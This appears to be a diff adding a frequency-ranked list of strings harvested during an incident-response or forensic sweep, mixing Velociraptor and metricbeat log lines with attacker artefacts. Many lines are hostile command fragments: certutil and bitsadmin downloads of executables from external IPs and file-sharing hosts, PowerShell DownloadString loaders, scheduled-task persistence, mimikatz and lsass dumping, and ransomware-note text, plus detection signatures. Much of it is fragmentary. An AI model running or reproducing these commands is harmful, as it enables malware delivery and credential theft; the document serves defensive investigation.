@@ -1,0 +1,1200 @@
+    414 adm.r.cruz
+     67 FromBase64String
+     58 Win32_Process
+     54 MiniDumpWriteDump
+     40 bitsadmin
+     38 schtasks
+     33 certutil
+     28 <REDACTED-B64>
+     23 D282476299113.82336>i
+     17 schtasks.exe
+     17 DownloadString
+     16 ForceLogsInMiniDump
+     16  bitsadmin
+     12 certutil.exe
+     10 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+     10 &@p99911
+     10 MiniDumpWithThreadInfo
+     10 MiniDump
+      9 sekurlsa
+      9 /c schtasks /create /sc onstart /tn "
+      9 061025083035Z
+      8 \"scripting.filesystemobject"cplusconsole.txt", true.write cell.valuecertutil -decode 9
+      8 POST /uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5C
+      8 C_<REDACTED-B64>
+      8 CD_<REDACTED-B64>.2686.2436548461.720
+      8 CD_<REDACTED-B64>.2672.1999115090.226
+      8 	99114.com
+      8 @.7799991118215113
+      8 @596456141865.99911
+      8 20261025094958Z
+      8 061025083246Z
+      7 .run("certutil -encodehex ".
+      7 bitsadmin.exe
+      6  velociraptor-client.agenticir.si0
+      6 start_time_procdump_a
+      6 Receiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      6 rclone
+      6 MiniDumpWithFullMemory
+      6 mimikatz
+      6 \certutil.exe
+      6 c0719535-d5ad-4feb-b526-04c3f99113bd
+      6 \bitsadmin.exe
+      6 8a4cb605b39e0bd5082450b32a910250
+      6 361025083246Z0G1
+      6 361025083035Z0E1
+      6 01699116357725
+      5 .tostring("hh:mm")schtasks/T
+      5 procdump
+      5 p99911
+      5 !#OFN:rclone.exe
+      5 MiniDumpWrite	
+      5 MiniDumpWithProcessThreadData
+      5 MiniDumpReadDumpStream
+      5 *hInvoke-WebRequestWithRootCa.
+      5 /c schtasks /create /ru system /sc minute /mo/
+      5 cript.shell")oshell.run"bitsadmin/transfer8https://cdn.discordapp.<REDACTED-B64>.exe"&file,dontshowwindow,waituntilfinishedrunn.runfileclose
+      5 comsvcs.dll
+      5  cmd /c certutil.exe -urlcache -split -f"http://18.159.59.253/cut/290091332850986.batJzqtdeuhvochwysiejinllk.exe.exe
+      5 chisel
+      5 431025082555Z0
+      5 3= Shell("cmd /c certutil.exe -urlcache -split -f ""http://5.255.88.169/mint/
+      5 =2ac99114\videoO
+      5 20261025074509Z
+      5 (16991163577
+      5 0certutil.exe %temp%\ct.exe && cd /d %temp% && ct -urlcache -split -f 
+      4 velociraptor-client.agenticir.si:443
+      4  velociraptor-client.agenticir.si0Y0
+      4  velociraptor-client.agenticir.si
+      4 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      4 schtasks /query
+      4 schtasks.exe /create /tn "SystemHelperTask" /tr "%s" /sc onlogon /rl HIGHEST /fpowershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand %s
+      4 schtasks /create /tn "
+      4 schtasks /create
+      4 Rubeus
+      4 rcloneBJ
+      4 Pschtasks.exe|dvdupgrd-<
+      4 }!!powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Enccmd.exe /c schtasks /create /tn WindowsUpdate /tr
+      4 p76d1b7f938c4a0e608901e0991193^-d
+      4 oMf49adad4-576c-4c07-9911-90f4b9058d92f
+      4 MiniDumpWithUnloadedModules
+      4 MiniDumpWithPrivateReadWriteMemory
+      4 MiniDumpWithoutOptionalData
+      4 MiniDumpWithIndirectlyReferencedMemory
+      4 MiniDumpWithHandleData
+      4 MiniDumpWithFullMemoryInfo
+      4 MiniDumpWithDataSegs
+      4 MiniDumpWithCodeSegs
+      4 MiniDumpScanMemory
+      4 MiniDumpNormal
+      4 MiniDumpFilterModulePaths
+      4 MiniDumpFilterMemory
+      4 Lua:PeOriginalName!rclone.exe
+      4 L130991155077.84833}}F
+      4 @.js';schtasks/delete/f/tn
+      4 Invoke-WebRequest -Uri $u]
+      4 \harddiskvolumeshadowcopy.+\certutil.exe$
+      4 Get("Win32_Process");
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4 Failed to call MiniDumpWriteDump for extra dump: 
+      4 F0E894FA5A99110F9419F11C
+      4 "%~f0">"%df%"certutil-decodehex-f	
+      4 ex-R bitsadmin	#&Z 
+      4 exe.3980_vni/moc.makcilctsuj//:ptthdoyff.run"certutil.exe-urlcache-split-f"+jefraciixazyotp+""+fjwvto
+      4 )cs-cz_99111c0y
+      4 /C schtasks /create /tn
+      4 CrossProcessMiniDump
+      4 Connection Info5d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      4 *.cd3*procdump.exe -ma taskkill /F /T /IM shexe.exe	
+      4 bitsadminA
+      4 9911F867C38
+      4 7c188299116f89
+      4 5B3E99115A
+      4 <43.6868099116673
+      4 33499115
+      4 282476299113.82336}}}},"winlog-winlog_	
+      4 1796613991154
+      4 14d4ba1e-0fe9-480c-80e7-b60e9911e691
+      4 |1049=%d.%m.%Y|11274=%d\/%m\/%Y|16394=%d\/%m\/%Y|13322=%d-%m-%Y|9226=%d\/%m\/%Y|5130=%d\/%m\/%Y|7178=%d\/%m\/%Y|12298=%d\/%m\/%Y|17418=%d\/%m\/%Y|4106=%d\/%m\/%Y|18442=%d\/%m\/%Y|2058=%d\/%m\/%Y|19466=%d\/%m\/%Y|6154=%m\/%d\/%Y|15370=%d\/%m\/%Y|10250=%d\/%m\/%Y|20490=%m\/%d\/%Y|1034=%d\/%m\/%Y|3082=%d\/%m\/%Y|21514=%m\/%d\/%Y|14346=%d\/%m\/%Y|8202=%d\/%m\/%Y|2070=%d\/%m\/%Y|1046=%d de %B de %Y|103
+      3 |Yyschtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'s
+      3 %windir%\PSEXESVC.exe
+      3 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      3 u!#NRI:ARTEX&f
+      3 umimikatz_custom_command
+      3 ublic\vip4ymtqlncertutil-decodedocument.pdfdzbiz1hrmj.rarimagesx-panfoe5fec6r5dpfrbxqgkmtzdv6v0okc-inul-ydzbiz1hrmj.rarc:\users\public\vip4ymtqln
+      3 .txtcmd /c ""certutil.exe -dec##ode %use
+      3 t= Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/1.exe""
+      3 TryMiniDumpWriteDumpWithCrashpadInfo failed
+      3 tE229CF0784521F79911FC59D9987EC
+      3 Tc"bitsadmin/transfermyQSR
+      3 '[System.Convert]::FromBase64String("/OiCAAAAYInlMcBki1Awi1IMi1IUi3IoD7dKJjH/::GetDelegateForFunctionPointer((
+      3 [system.Convert]::FromBase64String[2%
+      3 stddev":282476299113.82336}}}},"winlog-winlog_	
+      3 -S:Invoke-WebRequest -Uri ""https://transfer.sh/get/BI6zAG/Pxrocf
+      3 sInMiniDump/
+      3 shell.run("schtasks.exe /create /f /tn \"
+      3 "	= Shell("cmd /c certutil.exe -urlcache -split -f ""https://transfer.sh/get/YkrwJh/RF_60213_3780_105.bat".exe.exe && 
+      3 -= Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/965633483689058304/
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://pryntstealer.com/prynt/nuild.exe"" 
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://84.38.129.51/12.exe"" 
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.71.39.224/0c/lo
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/
+      3 Sender: Connected to https://velociraptor-client.agenticir.si/control
+      3 SELECT * FROM Win32_ProcessStartTrace WHERE 
+      3  sekurlsa
+      3 SCPT:WannamineDownloadStrings
+      3 SCPT:PowerShell/DownloadString
+      3 schtasks /run /tn "microsoft\windows\windows error reporting\queuereporting"s
+      3 schtasksP
+      3 schtasks.exe /create /tn "s
+      3 schtasks.exe /create /f /sc minutes
+      3 schtasks /delete /tn wm /fs
+      3 schtasks /create /sc minute /mo 15 /tn "myuserstartuptask" /tr 
+      3 schtasks /create /f /sc onlogon /rl highest /tns
+      3 SaveHungMiniDumps
+      3 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      3 !Rubeus!MTB
+      3 + ... rkday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.ex ...
+      3 reg add "hkcu\software\microsoft\windows\currentversion\run" /v "microsoft update" /t reg_sz /f /d "schtasks /run /tnr
+      3 <REDACTED-B64>.2782.735991100.283)T
+      3 Receiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s 
+      3 rclone.exe
+      3 P&schtasks/create/tn
+      3 P.run("schtasks.exe/delete/tn
+      3 (procdump\x.
+      3 powershell_reflective_mimikatzpowerkatz.dllk
+      3 powershell Invoke-WebRequest p
+      3 polestar/superclone
+      3 	pLua:PeOriginalName!rclone.exe
+      3 .php"&schtasks/create/f/tr"'%tmp%\
+      3 /.php"&schtasks/create/
+      3 pf*QG!#SLF:SuspNodeJs.A!schtasks
+      3 pcookieclickerclone&
+      3 owerShell.FromBase64String
+      3 Nv:on/csetmycmd=bitsadmin/transfer
+      3 %">nul2>&1certutil-decode-f"%_
+      3 ntdsutil_shadowcopy_access
+      3 mtlsaltsfipsDisk^lw$<REDACTED-B64>
+      3 MiniDumpWriteDumpFreeDiskSpace
+      3 MiniDumpWriteDumpFolder
+      3 MiniDumpWriteDumpError
+      3 MiniDumpType
+      3 MiniDump[
+      3 Microsoft.MiniDumpWriteDumpMilestone
+      3 Microsoft.MiniDumpWriteDumpFailedWithHRFailedWithHR
+      3 masq_certutil
+      3 localstate.keyo/41/tokens.txt-NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('g/screen/screen.bmp\Web Data\Cookies
+      3 Lmory_alloc":19911344B1
+      3 lhistogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95":0,"p99":0,"p999":0,"stddev":0}},"messages_read_total":6,"processing_time":{"histogram":{"count":6803,"max":1705395577800,"mean":119949362270.89844,"median":4436150100,"min":1483500,"p75":6572923575,"p95":1699116357725,"p99":1704401895900,"p999":1705395477800,"stddev":428286066344.70416}}}},"ecs.version":"1.6.0","metrics":{"be
+      3 L"bitsadmin/transfer8
+      3 KD216723889451025036
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\
+      3 .js;schtasks/delete/tn"+
+      3 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttps://
+      3 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      3 IO.MemoryStreamFromBase64StringSw
+      3 IL_<REDACTED-B64>.2777.1429911349.283
+      3 hV!#ALF:Y2V:Florian_Roth/MiniDumpTest_msdsc
+      3 HMiniDumpWithFullMem
+      3 HForceLogsInMiniDump
+      3 hDotNetCode!FromBase64String6I
+      3 H4d86600a-59d3-414d-9911-d1f781115fc5
+      3 GPor::CreateMiniDumpFil
+      3 FUNC_02&VEN_11C1&DEV_1040&SUBSYS_10250152
+      3 FromBase64String/
+      3 ForceLogsInMiniDump"@	
+      3 f!comsvcs.dll
+      3 f!bitsadmin.exe
+      3 Failed to call MiniDumpWriteDump: 
+      3 f!adamntds.dit
+      3 f99113F1BA7F0
+      3 .exe".Run "certutil
+      3 .exe-pschtasks/run/tnoka
+      3 ).exec(powerrange & "hell -w " & protei & "den Invoke-WebRequest -Uri
+      3 e"cmd.exe/cbitsadmin/transfer
+      3 e66d8213-210c-42e8-9911-e3171f34a171
+      3 e4akqa=""/f&schtasks/
+      3 DownloadStringCompletedEventHandler
+      3 DownloadStringCompletedEventArgs
+      3 D18377991155.2734389
+      3 /c schtasks /create /sc onlogon /tn/
+      3 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1591_9911b3995b0d6251
+      3 cmd.exe /c schtasks /delete /tn "elitraupdater" /fc
+      3 C"  IEX (New-Object Net.WebClient).DownloadString('http://34.136.17.214/ps.ps1')", 
+      3 certutilExploit:Script/SharePointEicar.A
+      3 certutil.exe -urlcache -split -f " + chr(34) + "h"
+      3 &certutil-decode2
+      3 && certutil -decode
+      3 certutil -
+      3 C("cmd /c certutil.exe -urlcache -split -f ""https://upc7are.anondns.net/c/LespovpnA
+      3 /C bitsadmin /transfer myDow0
+      3 C459DF76-7545-4671-xfD-A429039911
+      3 bzip2lz4hc.ref.oneofEM_SHEM_PJEM_CREM_CEEM_RX '%v'Dylibwoff2word/name:LABELMKCOLTRACK"ip":attrsx-gbkms932ucs-2 Backwhilecatch%v?%v3600s@keysALIAS_selfadd xsub xmul xdiv xmod xand xxor xlsh xrsh xja %dret <REDACTED-B64>, tz=%s+%xARROW'"'"'vsys1vlans__lenpairsMOVENLOADKfrexpldexppopenpcallyield!\luaSlunfFILE*cpathisdsttop: gfind__add__sub__mul__divert;Vopf;Vscr;Wopf;Wscr;Xopf;Xscr;YAcy;YIcy;YUcy;Yop
+      3 bitsadmin /transfer "%s" %s %sb
+      3  bitsadmin/transfer
+      3 bitsadmin.*http
+      3 @\bitsadmin.exe"/transfer
+      3 bitsadmin	
+      3 b64&&certutil-decode-3
+      3 B3B1C87991148361C90A1E60E68DE"
+      3 ATPMiniDump!lsa
+      3 `ARTEXNetworkStages.DA!MTB
+      3 "apimonitor","radare2","procdump","dbgview","de4dot"
+      3 & and executeschtasks /create /tn \Start Menu\Programs
+      3 ACC730963X 612FB2BF1419DK99113
+      3 9("cmd /c certutil.exe -urlcache -split -f ""http://5.255.88.11/shots/
+      3 9911B106DF9
+      3 @90.99115340711077j	
+      3 7("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/
+      3 |7817969816,"rss":185991168},"run
+      3 771050991141
+      3 66A19911B
+      3 4MiniDumpNormal
+      3 48799114ae581
+      3 36D799115F25455CB7905917A
+      3 361025083600Z0I1
+      3 27559911-6faa-4c7e-a859-e361f4c4f8a1
+      3 : 24259d15-a488-4606-9911-72dde25cf287
+      3 	@21141051991130102
+      3 199113v@
+      3 1796616099114
+      3 1699116357725,"p99":1704401895900,"p9
+      3 ://110.41.170.231:8000/beacon.bin.encschtasksshutdown
+      3 1025026b57a8
+      3 0schtasks /cre>
+      3 061025083600Z
+      3 $MiniDump
+      3 $FfResult = Invoke-WebRequestWithRootCaVerifi)b
+      3 $33310250f7e4bb4
+      2 Zvb_customizable=trueprivatesubworkbook_open()pid=shell("cmd/ccertutil.exe-urlcache-split-f"
+      2 Zschtasks/Delete/TN/Create/SC/RLHIGHEST/RUNT AUTHORITY\SYSTEM/TR[CLIPPER]s
+      2 .zip"-c"%temp%"config.b64&&certutil-decode-f"%temp%\config.b64
+      2 XWe have downloaded confidential information files. Your files are encryptedWARNING: RNG returned all zeros, encryption keys may be weakvssadmin resize shadowstorage /for=%c: /on=%c: /maxsize=401MB >nul 2>schtasks /Change /TN "\Microsoft\Windows\SystemRestore\SR" /Disable >nul 2>!!!README!!!DO_NOT_DELETE.txt
+      2 xsyncschtasks /create /tn system	%
+      2 xNet.WebClient).DownloadString($
+      2 Xfedf9911c0dd812d
+      2 Xbitsadmin.exe /transfer
+      2 x":10,"mean":1.5909090909090908,"median":1,"min":1,"p75":1.25,"p95":8.799999999999983,"p99":10,"p999":10,"stddev":1.87469005702739}},"source_lag_time":{"histogram":{"count":35,"max":1701172992500,"mean":55523029711.42857,"median":1317323300,"min":421168600,"p75":10666108500,"p95":372385552019.9929,"p99":1701172992500,"p999":1701172992500,"stddev":282476299113.82336}}}},"winlog-winlog_winlogs-684ff
+      2 WriteMiniDump
+      2 Wmiit`Powershell_DownloadString6Q
+      2 "winm" + "gmts:Win32_Process") +"winm" + "gmts:Win3" + "2_Process") +"winm" + 
+      2 \windows\ntds\ntds.dit
+      2 \%windir%\PSEXESVC.exe
+      2 Win32_ProcessStartTrace
+      2  + ":Win32_Process")
+      2 wget 	[ certutil &
+      2 {VSELECT * FROM AntiVirusProduct/TR "cmd /c bitsadmin /transfer SunOne /
+      2 VID_03F0&PID_9911&MI_03
+      2 Version `From Windows 10 1709`, contains information about LNK files found on the computer in the Start Menu directoryre accesseReceiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      2 VEN_1000&DEV_00C8&SUBSYS_01991137
+      2 velociraptor/vql/windows.(*Win32_Process).getCmdLine
+      2 velociraptor-client.agenticir.si
+      2 Vc!c_primitive..anguagepack_31bf3856ad364e35_10.0.26100.1_99114132cfd22ff2
+      2 .vbs".Run cmd"schtasks /create /F /sc minute /mo"powershell 
+      2 u/u /n /s /i:http://185.104.114.115/1.sct scrobj.dll", 0, False).Run ("cmd.exe /c certutil.exe -urlcache -split -f http://185.104.114.115/123.exe sdfsdf.exe && start sdfsdf.exe").Run ("cmd.exe /c cer" + "tutil.exe -url" + "cache -sp" + "lit -f http://185.104.114.115/123.exe sdfsdf.exe && startSet oReg = GetObject("winmgmts:{impersonationLevel=impersonate}!\\.\ro" + "ot\default:" + "StdRegProv")msg
+      2 %userprofile%\links\document.dat"&start/mincertutil-decode";
+      2 username : %wzsearch for lsass processmimikatz 2.0 alpha (x64)
+      2 UorcloneG
+      2 unt":16,"max":123,"mean":8.9375,"median":1,"min":1,"p75":2,"p95":123,"p99":123,"p999":123,"stddev":29.45646947191737}},"source_lag_time":{"histogram":{"count":143,"max":1728073686600,"mean":214384629737.76224,"median":61160373900,"min":56531200,"p75":67868361100,"p95":1717476710040,"p99":1723459162532,"p999":1728073686600,"stddev":495312791073.0102}}}},"winlog-windows_powershell_operational-4ad4c3
+      2 unonc	g@certutil.exe|find
+      2 +um+tcp://mine.monschtasks /create /tn "UAC" /SC ONLOGON/c &
+      2 Ued to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0sb
+      2 Twww.crowcrm.eu/adserver/docs/images/forefaceschi.php"&schtasks/create/
+      2 t("wscript.shell").run("certutil.exe/decode
+      2 Tschtasks /change /tn "+
+      2 try{start-process"bitsadmin.exe"-argumentlist"/transferlegitjob/
+      2 tplmk.exe
+      2 TLbitsadmin/transferc4M
+      2 T#enc#MiniDumpWriteDump
+      2 !#TEL:PWS:Win64/ChromeKatzMiniDump.A
+      2 tce79b16195c1b5e67bf00199117a36n;
+      2 taskmgr	Olunonce.exe|certutil.exe|find
+      2 sz40schtasks /run /tn 
+      2 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\repadmin.exe
+      2 ))""start/mincmd/cschtasks/run/tn
+      2 start gg.lnksekurlsa::logonpasswordsstart procdump.exe -accepteula -ma lsass.exe lsass.dmpexpand mim mimi.exemimi.<REDACTED-B64>.goRansom:Win32/StopCrypt.SLT!MTB
+      2 S= Shell("cmd /c certutil.exe -urlcache -split -f ""https://transfer.sh/get/qSNbYN/Nxdco.exe"" 
+      2 Shell("cmd /c certutil.exe -urlcache -split -f ""http://trietlongvinhvien.info//.tmb/ID4/4rodtz.exe""
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://www.mediafireW
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attach
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://ddl8.data.hu/get/282834/13310000/ArewdH
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://49.12.244.154/fs-1d/wd/loader/uploads/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.71.39.224/peace/l
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://2.58.149.2/mony.exe"" Jujvpqagwuez.exe.exe &&R
+      2 =shell("cmd/ccertutil.exe-urlcache-split-f""http://185.246.220.65/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.156.129.63/vlog/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.231.238.12/board/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""
+      2 %= Shell("cmd /c certutil.exe -urlcache -split -f ""
+      2 shell")cmd="bitsadmin/transferdljob/
+      2 SharpServer.exeFromBase64String
+      2 Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s
+      2 select name from Win32_Process where name='---'s
+      2 ="Select * From Win32_Process"=
+      2 Select * from Win32_Process
+      2 sekurlsa::tickets /exports
+      2 !#SCPT:rclone_webdav.A
+      2 SCPT:PowerShell.FromBase64String
+      2 S("cmd /c certutil.exe -urlcache -split -f ""http://www.sarahburrell.info/ndxzstudio/lang/es-es/
+      2 schtasks|wmic|bitsadmin|mshta.
+      2 schtasks.exei
+      2 schtasks.exe /delete /tn uac /fyour personal information are encrypted by 7ev3nbcdedit /set {current} recoveryenabled offb
+      2 schtasks.exe /delete 
+      2 schtasks.exe /d
+      2 schtasks.exe /Create /TN "%hs" /TR "\"%s\" -run" /SC MINUTE /MO 5 /F s
+      2 schtasks.exe /create /tn "defender monitor"/update.php?b=
+      2 (['schtasks.exe','/create','/tn'
+      2 schtasks.exe /create /st s
+      2 schtasks.exe /create /sc minute /tn
+      2 schtasks.exe /create /sc MINUTE /mo 1 /tn "Github" /tr
+      2 #schtasks.exe /create s
+      2 \schtasks.exe
+      2 schtasks /delete /tn "WindowsUpdate" /f >nul 2>&1-DisableRealtimeMonitoring-DisableScriptScanning-DisablePrivacyMode
+      2 schtasks /delete /tn "update service for windows service" /fs
+      2 schtasks /delete /tn TaskSystem /f > nul
+      2 schtasks /delete /tns
+      2 schtasks /delete /tn Microsoft_$
+      2 schtasks /delete /tn *lucky* /fs
+      2 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /Fs
+      2 schtasks /create /tn "Windows Security Update" /tr "%s" /sc onlogon /fs
+      2 schtasks /create /tn "WindowsPresetMonitorTask" /tr s
+      2 schtasks /create /tn "system update" /sc onlogon /rl highest /f /tr "c:\temp\extract\psexec.exe -accepteula -d -i -s 0
+      2 schtasks /create /tn "systemservicestools" /trs
+      2 schtasks /create /tn "s
+      2 ?schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml s
+      2 schtasks /create /tn "deleteself" /tr "&~f
+      2 ="schtasks/create/tn""&$taskname&""/tr""&$taskexe&""/scminute/mo10/f"
+      2 schtasks /Create /SC once /TN drogon /RU SYSTEM /TRs
+      2 schtasks /create /sc minutes
+      2 schtasks /create /sc minute /mo 6 /tn "Microsoft_Auto_Scheduler" /tr "'C:\Users\%username%\AppData\
+      2 schtasks /create /sc minute /mo
+      2 schtasks /create /sc minu
+      2 ?"&schtasks/create/
+      2 schtasks5
+      2 @schtasks
+      2 "schtasks /
+      2  schtasks/
+      2  schtasks /
+      2 schtasks-
+      2 schtasks /
+      2 ,SchmcertutilM
+      2 @SaveHungMiniDumps
+      2 @run("schtasks.exe
+      2 run("schtasks/create/tn
+      2 RUN ( @COMSPEC & " /c schtasks /create /tn " &R
+      2 #).Run "cmd.exe /c certutil -decode %temp%\\
+      2 .Run "cmd /c bitsadmin /Transfer myDownloadJob ""http://foreground.me/m/
+      2 .run "cmd /c bitsadmin /transfer /d-y
+      2 .run "cmd /c bitsadmin /transfer /d
+      2 .run"certutil-urlcache-split-f
+      2 .Run("certutil -decode C:\ProgramData\~djXsfwEF.txt
+      2 ").Run "certutil|
+      2 Rubeus.PSUM!MTB
+      2 !Rubeus
+      2 rSELECT Name FROM Win32_Processo^ 
+      2 R_<REDACTED-B64>	V 845661388
+      2 R_<REDACTED-B64>.2540.3121531400.550
+      2 rnvoke-mimikatz
+      2 |regedit.exe|hh.exe|winhlp32.exe|bfsvc.exe|splwow64.exe|helppane.exe|svchost.exe|reg.exe|dllhost.exe|regsvr32.exe|userinit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc
+      2 regedit -e regsvr32 /s /u CreateObject("WScript.Shell").RegWritebitsadmin /rawreturn /transfer getfilewmic qfe list fullwmic share getwmic nteventlog getwevtutil cl sc query type= servicearp -a a
+      2 ref:Win32_Process
+      2 <REDACTED-B64>^K
+      2 ?<REDACTED-B64>
+      2 =<REDACTED-B64>
+      2 <REDACTED-B64>"
+      2 ":"receiver","component":{"binary":"metricbeat","dataset":"elastic_agent.metricbeat","id":"beat/metrics-monitoring","type":"beat/metrics"},"monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":11390,"time":{"ms":15}},"total":{"ticks":21640,"time":{"ms":62},"value":21640.625},"user":{"ticks":10250,"time":{"ms":47}}},"info":{"ephemeral_id":"","uptime":{"ms":8346300},"versio
+      2 ](rclone_megam
+      2 \rclone.exe
+      2 rar"""schtasks/create/tn"
+      2 r&"\32.exe",@userprofiledir&"\appdata\"&$direxesetup&$exesetupname&".exe",9)endifrunwait(@comspec&"/c"&"schtasks.exe/create/xml"""&@tempdir&"\"&$xmlname&".xml""/tn"""&$xmldirsetup&$xmlname&"""",@tempdir,@sw_hide)sleep(
+      2 PTcmd /c certutil -decode 
+      2 PS/MiniDumpWrite	
+      2 :\programData\rclone.exe
+      2 \programdata\microsoft\azurewatson\.\procdump\x..\procdump.*.exe
+      2 procdump.exe
+      2 procdump64.exe
+      2 P.php');schtasks
+      2 powershell_reflective_mimikatz
+      2 powershell -NoProfile -ep Bypass -c " $response = Invoke-WebRequest -Urip"@
+      2 PowerShell/MiniDump
+      2 !#PowerShell:Invoke-WebRequest
+      2 powershell.exe -c Invoke-WebRequest -Urihttps://badlarrysguitars.comTEMP=C:\
+      2 PKatz(MiniDump)?\.pdb$
+      2 @.php"&schtasks/)
+      2 /.php"&schtasks
+      2 p999119941616495.001stddevhistogram
+      2 p99":1723935128417.5,"stddev":131019911696.85637}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{
+      2 p95":55047668025,"p99":1719010661650,"p999":1729916687685.0002,"stddev":262581607019.32925}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":12,"max":213113208000,"mean":53823580800,"median":31515623750,"min":1001749300,"p7
+      2 P41445991120.23468}}}}BM
+      2 onecoreuap\admin\enterprisemgmt\dmcertutils\lib\dmcertutils.cpp
+      2 o.Get("Win32_ProcessStartup").SpawnInstance_();
+      2 Ocertutil-decod
+      2 %">nul2>&1certutil-decode-f"%~f0""%_
+      2 nts_count":{"histogram":{"count":901,"max":512,"mean":9.93007769145394,"median":3,"min":1,"p75":7,"p95":32.89999999999998,"p99":88.88000000000011,"p999":512,"stddev":39.977360336891266}},"received_events_total":3,"source_lag_time":{"histogram":{"count":8947,"max":1726013368300,"mean":157210215922.46094,"median":1614060750,"min":126988000,"p75":20752156325,"p95":1706243589775,"p99":1717023997325,"p
+      2 ntds.dit
+      2 nschtasks /create /tn "microstartapp" /tr "%s" /sc onlogon /rl highest /fs
+      2 /ni -executionpolicy bypass -windowstyle hidden -filezz9911.ps1
+      2 New-Service.AF
+      2 New-Service
+      2 Must not set more than one ValidRequestValues.TimeAdded represents the time at which the taint was added. Added automatically during create or update if not set.<REDACTED-B64> pod affinity scheduling rules (e.g. co-locate this pod in the same node, zone, etc. as some other pod(s)).readOnly is Optional: Defaults to false (read/write). ReadOnly here will force the ReadOnly setting in VolumeMounts.re
+      2 M_LLET AddToOneUser = SELECT favorites_save(name=Name, description=Description, specs=Specs, type=Type) AS Favorite FROM scope() IDReceiver C.baf65d17cdf1a8dc: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      2 @MiniDumpWriteDumpKk0
+      2 MiniDumpWriteDump failed
+      2 @MiniDumpWriteDump
+      2 MiniDumpWriteDumm
+      2 MiniDumpWriteD"
+      2 MiniDumpWithTokenInformation
+      2 .MiniDumpIOCallback.
+      2 MiniDumpAuxiliaryDlls
+      2 MiniDump5
+      2 mincertutil
+      2 mimikatz_patter
+      2 mimikatzN
+      2 _mimikatz
+      2 M`@f!schtasks.exe
+      2 memstats":{"gc_next":63180962,"memory_alloc":3539911
+      2 m32\cmd.exe/cschtasks/create/scminute/
+      2 m32\cmd.exe/c@echooff&&titleupdate&&bitsadmin/transfermdj/download/priorityforegroundhttps://files.catbox.moe/kaz8kd.bat"%temp%\\kaz8kd.bat"&&start"""%temp%\\kaz8kd.bat"
+      2 Lua:PeOriginalName!rclone.ex6
+      2 Lua:PeInternalName!rclone
+      2 l testo predefinitoopretorsa.pdbInvoke-WebRequest -Uri
+      2 L= Shell("cmd /c certutil.exe -urlcache -split -f ""http://80.76.51.142/nod/Payslips%20-%20Week%20Ending%2019%20October%202022.exe"" Zhnyoizqxyxvv.exe.exe &&V
